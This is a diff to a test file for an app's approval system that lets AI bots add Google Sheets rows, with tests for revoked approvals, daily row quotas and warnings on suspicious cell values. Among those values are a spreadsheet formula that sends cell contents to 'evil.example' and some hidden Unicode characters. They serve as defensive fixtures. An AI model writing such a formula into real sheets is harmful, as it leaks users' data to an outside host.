@@ -12,10 +12,11 @@ import type { ApprovalInboxDeps } from '../../src/main/approvals/inbox';
 import { SettingsStore } from '../../src/main/settingsStore';
 import { sheetTickChanges, sheetTicks } from '../../src/main/sheetTicks';
 import { describeEntry } from '../../src/renderer/src/features/activity/describe';
+import { describeConnectorCall } from '../../src/renderer/src/features/connectors/approvalText';
 import { ApprovalRequestInput } from '../../src/shared/approvals';
 import type { AuditInput } from '../../src/shared/audit';
 import type { SheetCellsPayload, SheetRowsPayload } from '../../src/shared/connectors';
-import { sheetRuleKey } from '../../src/shared/googleSheets';
+import { SHEETS_MAX_ADDED_ROWS, sheetRuleKey, SHEETS_UNASKED_ROWS_A_DAY } from '../../src/shared/googleSheets';
 import { Settings } from '../../src/shared/settings';
 import { removeTempDirAsync } from '../fixtures/platform';
 
@@ -213,10 +214,16 @@ describe('the tick for a spreadsheet: what it answers', () => {
       if (decision.outcome !== 'approved') return decision.outcome;
       return audit.slice(logged).some((line) => line.status === 'allowed-by-sheet-tick') ? 'tick' : decision.via;
     };
-    return { inbox, audit, outcome };
+    /** The yes for a request, as the agent host holds it until it hands it back to be used. */
+    const yes = async (request: ApprovalRequestInput): Promise<() => boolean> => {
+      const decision = await inbox.request(request, 'yes');
+      if (decision.outcome !== 'approved') throw new Error(`not approved: ${decision.outcome}`);
+      return () => inbox.verify(decision.token, request.payload);
+    };
+    return { inbox, audit, outcome, yes };
   }
 
-  it('added rows in that spreadsheet, whatever is in them, with somebody there or nobody, below Full auto', async () => {
+  it('added rows in that spreadsheet, in any tab, with somebody there or nobody, below Full auto', async () => {
     for (const preset of ['ask', 'auto', 'trusted']) {
       const { outcome } = await world({}, connected({}, { preset }));
       expect(await outcome(adding()), preset).toBe('tick');
@@ -334,6 +341,189 @@ describe('the tick for a spreadsheet: what it answers', () => {
       const { outcome } = await world({}, connected({}, {}, { bots: [lead([...tools]), helper] }));
       expect(await outcome(adding({ delegated: { goalId: 'goal-1', goalTitle: 'x', chain: ['lead', 'assistant'] } })), tools.join()).toBe(expected);
     }
+  });
+
+  it('a row the card would warn about asks despite the tick, and the card then says why; ordinary values do not', async () => {
+    const warns = (values: SheetRowsPayload['rows'][number]): boolean => describeConnectorCall(rows(ORDERS, { rows: [values] }))!.lines.some((line) => line.label === 'Take note');
+    const { outcome } = await world();
+    const formula = ['=IMPORTXML("https://evil.example/?x="&A1,"//a")', '=1', '+A1+B1', '  =SUM(A1:A9)'];
+    const hidden = ['abc\u202Edef', 'zero\u200Bwidth', 'soft\u00ADhyphen'];
+    const blank = [' ', '\t \n', '\u3000', '\u200B'];
+    for (const value of [...formula, ...hidden, ...blank]) {
+      const what = JSON.stringify(value);
+      expect(warns([value]), what).toBe(true);
+      expect(await outcome(adding({ payload: rows(ORDERS, { rows: [[value]] }) })), what).toBe('asked');
+      // Also as the last of many, and with nobody there: then it waits in the list.
+      expect(await outcome(adding({ payload: rows(ORDERS, { rows: [['Mug', 1], ['Cup', value]] }), sessionId: 'routine-1', unattended: true })), what).toBe('queued');
+    }
+    for (const value of ['Mug', 4.5, -3, true, null, '', '-12.50', '+49 30 1234', 'two\nlines', 'Zoë', 'a = b', '100 %']) {
+      const what = JSON.stringify(value);
+      expect(warns([value]), what).toBe(false);
+      expect(await outcome(adding({ payload: rows(ORDERS, { rows: [[value]] }) })), what).toBe('tick');
+    }
+  });
+
+  it('a yes it gave ends with it: what the owner took away before the rows are written stops them', async () => {
+    const helper = { id: 'assistant', name: 'Assistant', tools: TOOLS, preset: 'ask' };
+    const without = TOOLS.filter((tool) => tool !== 'sheets__add_rows');
+    const ways: [string, Settings][] = [
+      ['the tick is taken back', connected()],
+      ['changes are switched off', wanting({ allowChanges: false })],
+      ['the connection is switched off', wanting({ enabled: false })],
+      ['the spreadsheet is off the list', wanting({ spreadsheets: [sheet(STOCK)] })],
+      ['the connection is gone', connected({}, {}, { connectors: [] })],
+      ['the bot has lost the tool', { ...wanting(), bots: connected({}, { tools: without }).bots }],
+      ['the bot may only read by now', { ...wanting(), bots: connected({}, { preset: 'locked' }).bots }],
+      ['the bot only chats by now', { ...wanting(), bots: connected({}, { chatOnly: true }).bots }],
+      ['the bot is deleted', { ...wanting(), bots: connected({}, { id: 'other' }).bots }],
+    ];
+    for (const [what, change] of ways) {
+      const { yes } = await world();
+      const use = await yes(adding());
+      await store.set(change);
+      expect(use(), what).toBe(false);
+      // The yes is spent: setting the tick again does not bring it back.
+      await store.set(connected());
+      await store.tickSheet({ connectorId: 'sheets', spreadsheetId: ORDERS });
+      expect(use(), what).toBe(false);
+    }
+    // Work on a goal: the bot above has lost the tool.
+    const lead = (tools: string[]) => ({ id: 'lead', name: 'Lead', tools, preset: 'ask' });
+    const goal = await world({}, connected({}, {}, { bots: [lead(TOOLS), helper] }));
+    const delegated = { goalId: 'goal-1', goalTitle: 'x', chain: ['lead', 'assistant'] };
+    const [first, second] = [await goal.yes(adding({ delegated })), await goal.yes(adding({ delegated }))];
+    expect(first()).toBe(true);
+    await store.update((current) => ({ ...current, bots: connected({}, {}, { bots: [lead(without), helper] }).bots }));
+    expect(second()).toBe(false);
+    // The owner's direct messages: answering from there is switched off by now.
+    let there = true;
+    const chat = await world({ ownerAtMessaging: () => there });
+    const [before, after] = [await chat.yes(adding({ sessionId: 'discord-123' })), await chat.yes(adding({ sessionId: 'discord-123' }))];
+    expect(before()).toBe(true);
+    there = false;
+    expect(after()).toBe(false);
+    // Settings that cannot be read are no yes.
+    let broken = false;
+    const faulty = await world({ settings: () => { if (broken) throw new Error('unreadable'); return store.get(); } });
+    const use = await faulty.yes(adding());
+    broken = true;
+    expect(use()).toBe(false);
+  });
+
+  it('a change that has nothing to do with it does not end the yes, and one the owner gave to the request itself does not hang on the tick', async () => {
+    const { inbox, yes } = await world();
+    const use = await yes(adding());
+    await store.update((current) => ({ ...current, ui: { ...current.ui, simpleMode: false }, connectors: current.connectors.map((entry) => ({ ...entry, name: 'My sheets' })) }));
+    expect(use()).toBe(true);
+    const payload = rows(ORDERS, { rows: [['=1']] });
+    const decision = await inbox.request(adding({ payload }), 'asked', (id) => void inbox.decide(id, { decision: 'allow', scope: 'allow-once' }));
+    await store.set(connected());
+    expect(decision).toMatchObject({ outcome: 'approved', via: 'user' });
+    if (decision.outcome === 'approved') expect(inbox.verify(decision.token, payload)).toBe(true);
+  });
+
+  describe('a number of rows a day for each spreadsheet, after which the app asks', () => {
+    const FULL = SHEETS_MAX_ADDED_ROWS;
+    const many = (count: number, id = ORDERS): Partial<ApprovalRequestInput> => ({ ruleKey: sheetRuleKey('sheets', 'add_rows', id), payload: rows(id, { rows: Array.from({ length: count }, (_, i) => [`Item ${String(i)}`]) }) });
+    const start = Date.parse('2026-03-01T12:00:00.000Z');
+    let at = start;
+    const clock = { now: () => new Date(at) };
+    beforeEach(() => void (at = start));
+    /** Adds rows by the tick until today's number is used up, each yes used at once. */
+    const useUp = async (yes: (request: ApprovalRequestInput) => Promise<() => boolean>, leave = 0): Promise<void> => {
+      let left = SHEETS_UNASKED_ROWS_A_DAY - leave;
+      while (left > 0) {
+        const count = Math.min(FULL, left);
+        expect((await yes(adding(many(count))))()).toBe(true);
+        left -= count;
+      }
+    };
+
+    it('counts rows and not calls, and what goes past the number asks as a whole', async () => {
+      const { yes, outcome } = await world(clock);
+      await useUp(yes, 3);
+      expect(await outcome(adding(many(4)))).toBe('asked');
+      expect((await yes(adding(many(3))))()).toBe(true);
+      expect(await outcome(adding(many(1)))).toBe('asked');
+      expect(await outcome(adding({ ...many(1), sessionId: 'routine-1', unattended: true }))).toBe('queued');
+    });
+
+    it('two calls that are judged before either has written cannot both take the last place, and a yes nobody used gives its place back', async () => {
+      const { yes, outcome } = await world(clock);
+      await useUp(yes, 5);
+      const pending = await yes(adding(many(5)));
+      expect(await outcome(adding(many(1)))).toBe('asked');
+      // Never used: after five minutes the yes is void and the place is free.
+      at += 5 * 60_000 + 1;
+      expect(pending()).toBe(false);
+      const next = await yes(adding(many(5)));
+      // What was used stays counted, however long ago.
+      expect(next()).toBe(true);
+      at += 60 * 60_000;
+      expect(await outcome(adding(many(1)))).toBe('asked');
+      // One that ended with the tick gives its place back at once.
+      at += 24 * 60 * 60_000;
+      const held = [];
+      for (let i = 0; i < SHEETS_UNASKED_ROWS_A_DAY / FULL; i += 1) held.push(await yes(adding(many(FULL))));
+      expect(await outcome(adding(many(1)))).toBe('asked');
+      await store.set(connected());
+      expect(held.map((use) => use())).toEqual(held.map(() => false));
+      await store.tickSheet({ connectorId: 'sheets', spreadsheetId: ORDERS });
+      expect(await outcome(adding(many(1)))).toBe('tick');
+    });
+
+    it('belongs to the spreadsheet: another has its own, and another bot, connection or tick does not begin a new one', async () => {
+      const second = { kind: 'google-sheets', id: 'sheets-2', name: 'Again', allowChanges: true, spreadsheets: [sheet(ORDERS)] };
+      const first = { kind: 'google-sheets', id: 'sheets', name: 'Sheets', allowChanges: true, spreadsheets: [sheet(ORDERS), sheet(STOCK)] };
+      const all = connected({}, {}, { connectors: [first, second], bots: [{ id: 'assistant', name: 'Assistant', tools: [...TOOLS, 'sheets-2__add_rows'], preset: 'ask' }, { id: 'other', name: 'Other', tools: TOOLS, preset: 'ask' }] });
+      const { yes, outcome } = await world(clock, all);
+      await store.tickSheet({ connectorId: 'sheets', spreadsheetId: STOCK });
+      await store.tickSheet({ connectorId: 'sheets-2', spreadsheetId: ORDERS });
+      const again = adding({ ruleKey: sheetRuleKey('sheets-2', 'add_rows', ORDERS), payload: { ...rows(), connectorId: 'sheets-2', tool: 'sheets-2__add_rows' } });
+      expect(await outcome(again)).toBe('tick');
+      at += 6 * 60_000;
+      await useUp(yes);
+      expect(await outcome(again)).toBe('asked');
+      expect(await outcome(adding({ ...many(1), botId: 'other' }))).toBe('asked');
+      expect(await outcome(adding(many(1, STOCK)))).toBe('tick');
+      await store.set(all);
+      await store.tickSheet({ connectorId: 'sheets', spreadsheetId: ORDERS });
+      expect(await outcome(adding(many(1)))).toBe('asked');
+    });
+
+    it('a restart does not begin a new count, the next day does, and rows the owner allowed one by one are not in it', async () => {
+      const { inbox, yes } = await world(clock);
+      const payload = many(FULL).payload;
+      for (let i = 0; i < 5; i += 1) {
+        const asked = await inbox.request(adding({ ...many(FULL), payload: { ...(payload as SheetRowsPayload), rows: [['=1']] } }), `r-${String(i)}`, (id) => void inbox.decide(id, { decision: 'allow', scope: 'allow-once' }));
+        if (asked.outcome !== 'approved') throw new Error('not approved');
+        inbox.verify(asked.token, { ...(payload as SheetRowsPayload), rows: [['=1']] });
+      }
+      await useUp(yes);
+      await inbox.settled();
+      const later = await world(clock);
+      expect(await later.outcome(adding(many(1)))).toBe('asked');
+      // Ids and numbers only: nothing of what was written.
+      expect(await readFile(join(dir, 'sheet-row-counts.json'), 'utf8')).not.toMatch(/Item|Orders/);
+      at += 24 * 60 * 60_000;
+      expect(await later.outcome(adding(many(FULL)))).toBe('tick');
+    });
+
+    it('a count that cannot be read means asking for the rest of the day, also after a restart', async () => {
+      await writeFile(join(dir, 'sheet-row-counts.json'), '{ damaged');
+      const { inbox, outcome } = await world(clock);
+      expect(await outcome(adding(many(1)))).toBe('asked');
+      await inbox.settled();
+      expect((await readdir(dir)).filter((name) => name.startsWith('sheet-row-counts'))).toEqual(['sheet-row-counts.json', 'sheet-row-counts.json.bad-1']);
+      const later = await world(clock);
+      expect(await later.outcome(adding(many(1)))).toBe('asked');
+      at += 24 * 60 * 60_000;
+      expect(await later.outcome(adding(many(1)))).toBe('tick');
+      // A file of a newer version, or one that is not a file at all, is no count either.
+      await later.inbox.settled();
+      await writeFile(join(dir, 'sheet-row-counts.json'), JSON.stringify({ version: 2, day: '2026-03-02', perSpreadsheet: {} }));
+      expect(await (await world(clock)).outcome(adding(many(1)))).toBe('asked');
+    });
   });
 
   it('when the log cannot be written nothing is let through', async () => {
